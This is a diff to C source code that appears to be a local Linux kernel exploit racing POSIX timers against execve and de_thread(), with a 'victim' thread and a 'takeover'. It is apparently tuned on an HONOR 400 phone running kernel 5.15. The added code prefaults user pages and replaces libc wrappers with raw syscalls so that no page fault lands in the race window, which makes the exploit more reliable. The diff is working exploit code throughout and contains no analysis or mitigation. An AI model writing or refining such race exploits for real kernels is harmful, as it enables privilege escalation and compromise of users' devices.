@@ -2344,12 +2344,43 @@ static void plant_kill_group(pid_t t)
     (void)kill(t, SIGKILL);
 }
 
+/* The takeover's execve arguments.  Static arrays keep the addresses stable:
+ * exec_prefault() touches these same pages before the gate is armed
+ * (timer-core-state-d-hardening-plan §14). */
+static const char g_exec_path[] = "/proc/self/exe";
+static const char g_exec_arg0[] = "";
+static volatile char g_prefault_sink;
+
+static void prefault_byte(const char *p)
+{
+    g_prefault_sink = *(volatile const char *)p;
+}
+
+/* Make every user page the takeover's post-gate path touches resident before
+ * the gate's first hold starts.  On 5.15 the gate's mprotect holds
+ * mmap_write_lock (and mm->mmap_seq odd) for the whole walk, so a user page
+ * fault taken in the window aborts speculative fault handling and sleeps on
+ * mmap_read_lock until the hold releases: de_thread() never runs before h1
+ * and the old leader never queues (HONOR 400 5.15.194, S2).  With the PTEs
+ * already in the child's mm no fault is taken in the window.  All touches are
+ * plain memory accesses before g_gate_go releases the gate; no syscall is
+ * added to the window. */
+static void exec_prefault(void)
+{
+    prefault_byte(&g_exec_path[0]);
+    prefault_byte(&g_exec_path[sizeof g_exec_path - 2]);
+    prefault_byte(&g_exec_arg0[0]);
+    if (g_stage_page)
+        atomic_store(&g_stage_page->err, 0u); /* a writable PTE for stage_mark */
+    (void)now_ns(); /* clock_gettime/vDSO pages used by stage_mark */
+}
+
 static void *exec_thread(void *x)
 {
     struct sigevent ev_none, ev_victim;
     struct itimerspec dormant;
     char b = 'R', ack;
-    char *const argv[] = {(char *)"", NULL};
+    char *const argv[] = {(char *)g_exec_arg0, NULL};
     char *const envp[] = {NULL};
     (void)x;
     g_exec_cpu = pin_request(pinning_find(&g_layout, "victim"), "exec");
@@ -2417,6 +2448,9 @@ static void *exec_thread(void *x)
         stage_mark(3);
     for (volatile unsigned long i = 0; i < 5000000UL; i++)
         __asm__ volatile("" ::: "memory");
+    /* The pages the post-gate path touches are resident before the gate is
+     * released (timer-core-state-d-hardening-plan §14). */
+    exec_prefault();
     if (TRIGGER != TRIGGER_CORE_STATE && g_order)
     {
         /* Ordered release, killable P1: arm the gate's first hold and wait
@@ -2513,11 +2547,13 @@ static void *exec_thread(void *x)
         char a = 'A';
 
         (void)write(g_arm_w, &a, 1);
-        close(g_arm_w);
+        /* syscall()'s page was warmed by SYS_gettid before the window; the
+         * close() wrapper was not, so it stays out of the window. */
+        (void)syscall(SYS_close, g_arm_w);
         g_arm_w = -1;
     }
     stage_mark(4);
-    execve("/proc/self/exe", argv, envp);
+    syscall(SYS_execve, g_exec_path, argv, envp);
     if (g_stage_page)
     {
         atomic_store(&g_stage_page->err, (unsigned)errno);
